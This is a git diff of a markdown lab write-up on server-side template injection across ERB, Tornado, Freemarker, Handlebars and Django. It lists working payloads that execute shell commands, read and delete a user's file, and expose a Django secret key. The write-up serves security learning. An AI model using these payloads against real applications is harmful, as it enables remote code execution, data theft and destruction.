@@ -6,14 +6,12 @@
 
 ## Concept
 
-Server-Side Template Injection (SSTI) occurs when user input is embedded into a server-side template and executed by the template engine. Unlike client-side template injection, SSTI executes on the server, often leading to remote code execution (RCE), information disclosure, or full server compromise. The impact depends on the template engine in use (e.g. Jinja2, Freemarker, Handlebars, Twig, ERB) and whether the sandbox can be escaped.
-
-Prevention involves avoiding user input in templates, using logic-less templates, sandboxing the template engine, and strict input validation/sandboxing.
+Server-Side Template Injection (SSTI) occurs when user input is embedded into a server-side template and executed by the template engine. Can lead to RCE, information disclosure, full server compromise. Impact depends on template engine (Jinja2, Freemarker, Handlebars, Twig, ERB, Tornado, Django) and sandbox escape. Prevention: avoid user input in templates, logic-less templates, sandbox engine, strict validation.
 
 ---
 
 <details>
-<summary>1. Basic SSTI</summary>
+<summary>1. Basic server-side template injection</summary>
 
 **Screenshots:**
 
@@ -24,50 +22,30 @@ Prevention involves avoiding user input in templates, using logic-less templates
 ![System cat morale txt](images/01-basic-ssti/05-system-cat-morale-txt.png)
 ![System rm morale txt](images/01-basic-ssti/06-system-rm-morale-txt.png)
 
-Baseline request:
+Parameter: `message` in `GET /?message=...`
+
+**Payloads:**
 
 ```http
-GET /?message=Unfortunately%20this%20product%20is%20out%20of%20stock HTTP/2
-```
-
-Testing template injection with `${7*7}`:
-
-```http
+# Detection
 GET /?message=${7*7} HTTP/2
-```
+# Response: 49
 
-Response returns `49`, confirming template execution.
-
-RCE via `system("id")`:
-
-```http
+# RCE (ERB syntax)
 GET /?message=<%= system("id") %> HTTP/2
-```
-
-Listing Carlos's home directory:
-
-```http
 GET /?message=<%= system("ls /home/carlos") %> HTTP/2
-```
-
-Reading Carlos's morale file:
-
-```http
 GET /?message=<%= system("cat /home/carlos/morale.txt") %> HTTP/2
-```
-
-Deleting the morale file:
-
-```http
 GET /?message=<%= system("rm /home/carlos/morale.txt") %> HTTP/2
 ```
+
+Root cause: User input directly in ERB template without sanitization.
 
 </details>
 
 ---
 
 <details>
-<summary>2. SSTI in code context</summary>
+<summary>2. Basic server-side template injection (code context)</summary>
 
 **Screenshots:**
 
@@ -89,28 +67,34 @@ GET /?message=<%= system("rm /home/carlos/morale.txt") %> HTTP/2
 ![System cat morale txt](images/02-ssti-in-code-context/15-system-cat-morale-txt.png)
 ![System rm morale txt](images/02-ssti-in-code-context/16-system-rm-morale-txt.png)
 
-The lab has SSTI in a code context where the `nickname` parameter is embedded into a Tornado template. Changing the blog author display name to a nickname triggers template execution.
+Parameter: `nickname` in profile edit (Tornado template). Reflected in blog author display.
 
-Syntax error confirms injection with `7*7`:
+**Payloads:**
 
+```http
+# Detection (syntax error confirms)
+nickname=7*7
+# Error traceback shows tornado.template
+
+# Expression injection
+nickname=7*7
+# Response: HotdOg-49 (evaluated)
+
+# RCE
+nickname={{import os; os.system("whoami")}}
+nickname={{import os; os.system("ls -la /home/carlos")}}
+nickname={{import os; os.system("cat /home/carlos/morale.txt")}}
+nickname={{import os; os.system("rm /home/carlos/morale.txt")}}
 ```
-Internal Server Error
-No handlers could be found for logger "tornado.application"
-Traceback (most recent call last):
-  File "<string>", line 15, in <module>
-  File "/usr/local/lib/python2.7/dist-packages/tornado/template.py", line 317, in __init__
-```
 
-Injecting `7*7` via nickname results in `HotdOg-49` (the expression `7*7` evaluated to 49).
-
-RCE via `system("whoami")`, `system("ls -la /home/carlos")`, `system("cat /home/carlos/morale.txt")`, and `system("rm /home/carlos/morale.txt")` rendered in blog comments.
+Root cause: User input in Tornado template code context, Python `os.system` execution.
 
 </details>
 
 ---
 
 <details>
-<summary>3. Identifying template engines</summary>
+<summary>3. Server-side template injection using documentation</summary>
 
 **Screenshots:**
 
@@ -126,26 +110,23 @@ RCE via `system("whoami")`, `system("ls -la /home/carlos")`, `system("cat /home/
 ![Cat morale flag](images/03-identifying-template-engines/10-cat-morale-flag.png)
 ![Rm morale cleanup](images/03-identifying-template-engines/11-rm-morale-cleanup.png)
 
-The lab uses Freemarker template engine. Template input is reflected via `/product/template?productid=1`.
+Endpoint: `/product/template?productid=1` (Freemarker). Template input reflected.
 
-Freemarker debug/error reveals the template engine. Identification probe `${7*7}` returns `49`.
-
-Freemarker-specific identification:
+**Payloads:**
 
 ```freemarker
+# Detection
+${7*7}
+# Response: 49
+
+# Freemarker-specific identification
 <#assign name="freemarker">
-```
 
-RCE via Freemarker:
-
-```freemarker
+# RCE via Execute utility
 <#assign ex="freemarker.template.utility.Execute"?new()>
 ${ex("id")}
-```
 
-Reading files:
-
-```freemarker
+# File operations
 <#assign ex="freemarker.template.utility.Execute"?new()>
 ${ex("whoami")}
 ${ex("ls /home/carlos")}
@@ -153,12 +134,14 @@ ${ex("cat /home/carlos/morale.txt")}
 ${ex("rm /home/carlos/morale.txt")}
 ```
 
+Root cause: Freemarker `Execute` utility allows arbitrary command execution.
+
 </details>
 
 ---
 
 <details>
-<summary>4. Exploiting unknown template languages</summary>
+<summary>4. Server-side template injection in an unknown language with a documented exploit</summary>
 
 **Screenshots:**
 
@@ -170,11 +153,29 @@ ${ex("rm /home/carlos/morale.txt")}
 ![Exec cat home carlos morale txt](images/04-exploiting-unknown-template-languages/06-exec-cat-home-carlos-morale-txt.png)
 ![Exec rm home carlos morale txt](images/04-exploiting-unknown-template-languages/07-exec-rm-home-carlos-morale-txt.png)
 
-The lab uses an unknown template language (Handlebars). A fingerprint probe causes a parse error, identifying Handlebars.
+Parameter: `message` (Handlebars). Fingerprint probe causes parse error.
 
-Handlebars RCE payload (URL-encoded):
+**Payloads (Handlebars RCE chain):**
 
+```handlebars
+# Detection via fingerprint
+{{#with "s" as |string|}}
+{{#with "e"}}
+{{#with split as |conslist|}}
+{{this.pop}}
+{{this.push "constructor"}}
+{{this.pop}}
+{{#with "string".split as |codelist|}}
+{{this.pop}}
+{{this.push "return require('child_process').exec('sleep 10')"}}
+{{/with}}
+{{/with}}
+{{/with}}
+{{/with}}
 ```
+
+```handlebars
+# Read file
 {{#with "s" as |string|}}
 {{#with "e"}}
 {{#with split as |conslist|}}
@@ -190,29 +191,8 @@ Handlebars RCE payload (URL-encoded):
 {{/with}}
 ```
 
-Response takes ~10283ms (10-second delay via `sleep`), confirming blind RCE.
-
-Reading the morale file:
-
 ```handlebars
-{{#with "s" as |string|}}
-{{#with "e"}}
-{{#with split as |conslist|}}
-{{this.pop}}
-{{this.push "constructor"}}
-{{this.pop}}
-{{#with "string".split as |codelist|}}
-{{this.pop}}
-{{this.push "return require('child_process').exec('cat /home/carlos/morale.txt')"}}
-{{/with}}
-{{/with}}
-{{/with}}
-{{/with}}
-```
-
-Deleting the morale file:
-
-```handlebars
+# Delete file
 {{#with "s" as |string|}}
 {{#with "e"}}
 {{#with split as |conslist|}}
@@ -228,12 +208,16 @@ Deleting the morale file:
 {{/with}}
 ```
 
+Response time ~10283ms confirms blind RCE.
+
+Root cause: Handlebars prototype pollution → constructor access → `child_process.exec()` RCE.
+
 </details>
 
 ---
 
 <details>
-<summary>5. Information disclosure via user-supplied objects</summary>
+<summary>5. Server-side template injection with information disclosure via user-supplied objects</summary>
 
 **Screenshots:**
 
@@ -246,16 +230,43 @@ Deleting the morale file:
 ![Debug tag dumps template context](images/05-information-disclosure-user-supplied-objects/07-debug-tag-dumps-template-context.png)
 ![Settings secret key disclosed](images/05-information-disclosure-user-supplied-objects/08-settings-secret-key-disclosed.png)
 
-The lab uses Django template engine with user-supplied objects. Logging in as `content-manager` allows editing product templates.
+Login as `content-manager`, edit product templates (Django template engine).
 
-Fingerprint probe with Django template syntax causes an error, identifying Django.
-
-Using the `{% debug %}` tag dumps the template context, exposing the `settings` object including `SECRET_KEY`.
+**Payloads:**
 
 ```django
+# Fingerprint
+{{ 7*7 }}
+# Error confirms Django
+
+# Debug tag dumps full context including settings
 {% debug %}
 ```
 
-The `SECRET_KEY` is disclosed, which can be used to forge session cookies and escalate privileges.
+Response exposes `settings.SECRET_KEY` → can forge session cookies, privilege escalation.
+
+Root cause: Django `{% debug %}` tag exposes full template context including sensitive settings.
+
+</details>
+
+---
+
+<details>
+<summary>6. Server-side template injection in a sandboxed environment</summary>
+
+**Screenshots:**
+
+*No screenshots available yet for this section, maybe next time*
+
+</details>
+
+---
+
+<details>
+<summary>7. Server-side template injection with a custom exploit</summary>
+
+**Screenshots:**
+
+*No screenshots available yet for this section, maybe next time*
 
 </details>
